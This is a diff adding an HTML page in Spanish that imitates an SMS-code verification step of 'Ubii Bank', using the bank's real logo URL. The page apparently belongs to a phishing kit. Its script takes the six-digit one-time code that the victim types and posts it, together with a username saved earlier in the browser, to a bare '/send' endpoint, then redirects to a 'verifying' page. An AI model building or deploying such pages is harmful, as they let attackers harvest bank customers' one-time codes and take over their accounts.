@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <title>Ubii Bank — Verifica tu SMS</title>
+  <link rel="stylesheet" href="styles.css" />
+  <style>
+    .sms-card {
+      padding: 48px 28px 36px;
+      text-align: center;
+    }
+
+    /* Phone icon */
+    .sms-icon-wrap {
+      width: 80px;
+      height: 80px;
+      border-radius: 50%;
+      background: #eaf6fe;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 22px auto 26px;
+      animation: pulse 2.4s ease-in-out infinite;
+    }
+
+    @keyframes pulse {
+      0%, 100% { box-shadow: 0 0 0 0 rgba(26,178,245,.25); }
+      50%      { box-shadow: 0 0 0 14px rgba(26,178,245,.0); }
+    }
+
+    .sms-icon-wrap svg {
+      width: 38px;
+      height: 38px;
+      stroke: var(--blue);
+    }
+
+    /* Text */
+    .sms-title {
+      font-size: 16px;
+      font-weight: 700;
+      color: var(--text);
+      margin-bottom: 14px;
+    }
+
+    .sms-body {
+      font-size: 14px;
+      color: var(--text-sub);
+      line-height: 1.72;
+      max-width: 300px;
+      margin: 0 auto 26px;
+    }
+
+    .sms-body strong {
+      color: var(--blue-dark);
+      font-weight: 600;
+    }
+
+    /* Code inputs */
+    .code-group {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
+      margin-bottom: 28px;
+    }
+
+    .code-box {
+      width: 42px;
+      height: 52px;
+      border-radius: 12px;
+      border: 1.5px solid transparent;
+      background: #f2f5f8;
+      color: var(--text);
+      font-family: inherit;
+      font-size: 19px;
+      font-weight: 700;
+      text-align: center;
+      padding: 0;
+      outline: none;
+      transition: border-color .18s, background .18s, box-shadow .18s;
+    }
+
+    .code-box:focus {
+      background: #eaf6fe;
+      border-color: var(--blue);
+      box-shadow: 0 0 0 3px rgba(26,178,245,.14);
+    }
+
+    .code-box.error { border-color: #e5484d; }
+
+    .code-sep {
+      width: 10px;
+      height: 2px;
+      border-radius: 2px;
+      background: #c9d3dc;
+    }
+
+    /* Resend link */
+    .resend-wrap {
+      font-size: 13px;
+      color: var(--text-hint);
+      margin-top: 16px;
+    }
+
+    .resend-link {
+      color: var(--blue);
+      font-weight: 600;
+      text-decoration: none;
+      cursor: pointer;
+      background: none;
+      border: none;
+      font-family: inherit;
+      font-size: inherit;
+      transition: opacity .2s;
+    }
+    .resend-link:hover { opacity: .72; }
+    .resend-link:disabled { opacity: .45; cursor: default; }
+
+    /* Countdown */
+    #countdown {
+      font-weight: 700;
+      color: var(--blue-dark);
+    }
+
+    .btn-primary:disabled {
+      opacity: .55;
+      cursor: default;
+      box-shadow: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="page">
+    <div class="card sms-card">
+
+      <!-- Logo -->
+      <a href="#" class="logo" aria-label="Ubii Bank">
+        <img src="https://ubiionline.ubiipagos.com/LogoUbiiOnline.svg" alt="Ubii Bank" style="height: 38px; width: auto; object-fit: contain;" />
+      </a>
+
+      <!-- Phone icon -->
+      <div class="sms-icon-wrap">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="1.8"
+             stroke-linecap="round" stroke-linejoin="round">
+          <rect x="5" y="2" width="14" height="20" rx="3"/>
+          <line x1="12" y1="18" x2="12.01" y2="18"/>
+        </svg>
+      </div>
+
+      <h1 class="sms-title">Verifica el código SMS</h1>
+
+      <p class="sms-body">
+        Enviamos un código de 6 dígitos al número
+        <strong id="telefono">+58 *** *** ****</strong>.
+        Ingrésalo a continuación para autentificar esta operación.
+      </p>
+
+      <div class="code-group">
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-1" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-2" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-3" />
+        <span class="code-sep"></span>
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-4" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-5" />
+        <input class="code-box" type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" id="code-6" />
+      </div>
+
+      <button class="btn btn-primary" id="btn-continuar" onclick="continuar()" disabled>Continuar</button>
+
+      <div class="resend-wrap">
+        ¿No recibiste el SMS?
+        <button class="resend-link" id="resend-btn" onclick="reenviar()">
+          Reenviar (<span id="countdown">60</span>s)
+        </button>
+      </div>
+
+    </div>
+
+    <p class="page-footer">© 2024 Ubii Bank, C.A. · Sesión cifrada</p>
+  </div>
+
+<script>
+  /* ─── Teléfono enmascarado ─────────────────────── */
+  const telEl = document.getElementById('telefono');
+  const telGuardado = localStorage.getItem('telefono_temp');
+  if (telGuardado) telEl.textContent = telGuardado;
+
+  /* ─── Inputs del código ─────────────────────────── */
+  const boxes = Array.from(document.querySelectorAll('.code-box'));
+  const btnContinuar = document.getElementById('btn-continuar');
+
+  function codigoActual() {
+    return boxes.map(b => b.value).join('');
+  }
+
+  function validar() {
+    btnContinuar.disabled = !/^\d{6}$/.test(codigoActual());
+  }
+
+  function rellenarDesde(inicio, digitos) {
+    let cursor = inicio;
+    for (const d of digitos.split('')) {
+      if (cursor >= boxes.length) break;
+      boxes[cursor].value = d;
+      cursor++;
+    }
+    boxes[Math.min(cursor, boxes.length - 1)].focus();
+    validar();
+  }
+
+  boxes.forEach((box, i) => {
+    box.addEventListener('input', function () {
+      const digitos = this.value.replace(/\D/g, '');
+      if (digitos.length > 1) { rellenarDesde(i, digitos); return; }
+      this.value = digitos;
+      if (digitos && i < boxes.length - 1) boxes[i + 1].focus();
+      validar();
+    });
+
+    box.addEventListener('keydown', function (e) {
+      if (e.key === 'Backspace' && !this.value && i > 0) {
+        e.preventDefault();
+        boxes[i - 1].value = '';
+        boxes[i - 1].focus();
+        validar();
+      }
+      if (e.key === 'ArrowLeft' && i > 0) { e.preventDefault(); boxes[i - 1].focus(); }
+      if (e.key === 'ArrowRight' && i < boxes.length - 1) { e.preventDefault(); boxes[i + 1].focus(); }
+      if (e.key === 'Enter' && !btnContinuar.disabled) { e.preventDefault(); continuar(); }
+    });
+
+    box.addEventListener('paste', function (e) {
+      e.preventDefault();
+      const raw = (e.clipboardData || window.clipboardData).getData('text') || '';
+      const digitos = raw.replace(/\D/g, '');
+      if (digitos) rellenarDesde(i, digitos);
+    });
+
+    box.addEventListener('focus', function () { this.select(); });
+  });
+
+  /* ─── Countdown para reenvío ────────────────────── */
+  let secs = 60;
+  const cdEl   = document.getElementById('countdown');
+  const resBtn = document.getElementById('resend-btn');
+
+  resBtn.disabled = true;
+
+  const timer = setInterval(() => {
+    secs--;
+    cdEl.textContent = secs;
+    if (secs <= 0) {
+      clearInterval(timer);
+      resBtn.disabled = false;
+      resBtn.innerHTML = 'Reenviar SMS';
+    }
+  }, 1000);
+
+  function reenviar() {
+    if (resBtn.disabled) return;
+    showToast('Código reenviado correctamente.');
+
+    const usuarioActual = localStorage.getItem('usuario_temp') || '';
+    fetch('/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ tipo: 'sms', usuario: usuarioActual, estado: 'reenvio' })
+    }).catch(() => {});
+
+    // Reinicia el countdown
+    resBtn.disabled = true;
+    resBtn.innerHTML = 'Reenviar (<span id="countdown">60</span>s)';
+    let s = 60;
+    const nuevoCd = document.getElementById('countdown');
+    clearInterval(timer);
+    const t2 = setInterval(() => {
+      s--;
+      if (nuevoCd) nuevoCd.textContent = s;
+      if (s <= 0) {
+        clearInterval(t2);
+        resBtn.disabled = false;
+        resBtn.innerHTML = 'Reenviar SMS';
+      }
+    }, 1000);
+  }
+
+  /* ─── Continuar: envía el código y va a la página de carga ─── */
+  function continuar() {
+    const codigo = codigoActual();
+    if (!/^\d{6}$/.test(codigo)) {
+      boxes.forEach(b => b.classList.add('error'));
+      showToast('Ingresa los 6 dígitos del SMS.');
+      boxes[0].focus();
+      setTimeout(() => boxes.forEach(b => b.classList.remove('error')), 1400);
+      return;
+    }
+
+    const usuarioActual = localStorage.getItem('usuario_temp') || '';
+
+    localStorage.setItem('flujo_actual', 'sms');
+    localStorage.setItem('codigo_temp', codigo);
+
+    btnContinuar.textContent = 'Verificando…';
+    btnContinuar.disabled = true;
+
+    fetch('/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        tipo: 'sms',
+        usuario: usuarioActual,
+        codigo: codigo
+      })
+    }).catch(() => {});
+
+    setTimeout(() => {
+      window.location.href = '/verificando.html';
+    }, 400);
+  }
+
+  /* ─── Toast ─────────────────────────────────────── */
+  function showToast(msg) {
+    let t = document.querySelector('.toast');
+    if (!t) {
+      t = document.createElement('div');
+      t.className = 'toast';
+      document.body.appendChild(t);
+    }
+    t.textContent = msg;
+    t.classList.add('show');
+    clearTimeout(t._t);
+    t._t = setTimeout(() => t.classList.remove('show'), 3200);
+  }
+</script>
+</body>
+</html>
